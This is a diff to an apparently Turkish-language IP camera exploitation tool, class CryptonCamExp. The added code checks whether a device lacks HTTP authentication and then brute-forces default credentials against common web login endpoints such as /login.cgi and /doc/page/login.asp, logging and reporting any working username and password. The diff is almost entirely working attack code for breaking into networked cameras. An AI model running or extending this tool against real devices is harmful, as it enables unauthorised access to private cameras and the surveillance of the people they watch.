@@ -530,6 +530,19 @@ class CryptonCamExp:
             self._brute_force(ip, port, https)
 
     def _brute_force(self, ip, port, https):
+        # Önce şifresiz erişim: ana sayfa zaten 200 dönüyorsa HTTP auth yoktur,
+        # Basic/Digest denemesi yanlış pozitif üretir -> form girişine geç.
+        code, body, hdrs = http_get(ip, port, "/", https=https)
+        www_auth = hdrs.get("WWW-Authenticate") if hdrs else None
+        if code == 200 and not www_auth:
+            self.log(f"ℹ {ip}:{port} HTTP auth yok (form/JS girişi). "
+                     "Form girişi deneniyor...")
+            if self._form_brute_force(ip, port, https):
+                return
+            self.add_result(ip, port, "Giriş", "Form girişi: varsayılanlar tutmadı")
+            self.log(f"✖ {ip}:{port} form girişinde varsayılanlar tutmadı.")
+            return
+
         self.log(f"🔑 {ip}:{port} kaba kuvvet başlıyor ({len(DEFAULT_CREDS)} deneme)...")
         for user, pwd in DEFAULT_CREDS:
             if not self.scanning:
@@ -542,6 +555,27 @@ class CryptonCamExp:
                 return
         self.add_result(ip, port, "Giriş", "Varsayılan şifre tutmadı")
         self.log(f"✖ {ip}:{port} varsayılan şifrelerden hiçbiri tutmadı.")
+
+    def _form_brute_force(self, ip, port, https):
+        """Form tabanlı giriş yapan cihazlar için yaygın endpoint'leri dener."""
+        form_paths = ["/login", "/api/login", "/login.cgi", "/webui/login",
+                      "/form/login", "/doc/page/login.asp"]
+        for user, pwd in DEFAULT_CREDS[:20]:
+            if not self.scanning:
+                return False
+            for path in form_paths:
+                body = f"username={user}&password={pwd}"
+                code, resp = http_post(ip, port, path, body,
+                                       {"Content-Type":
+                                        "application/x-www-form-urlencoded"})
+                if code in (200, 302) and ("success" in resp.lower()
+                                           or "true" in resp.lower()):
+                    msg = f"FORM GİRİŞİ GEÇERLİ → {user} / {pwd} ({path})"
+                    self.log(f"✅ {ip}:{port} {msg}")
+                    self.add_result(ip, port, "Giriş", msg)
+                    self._report_cred(ip, port, msg)
+                    return True
+        return False
 
     def _full_test(self, ip, port):
         """Tabloda çift tıklanınca tek cihaza odaklı tam test."""
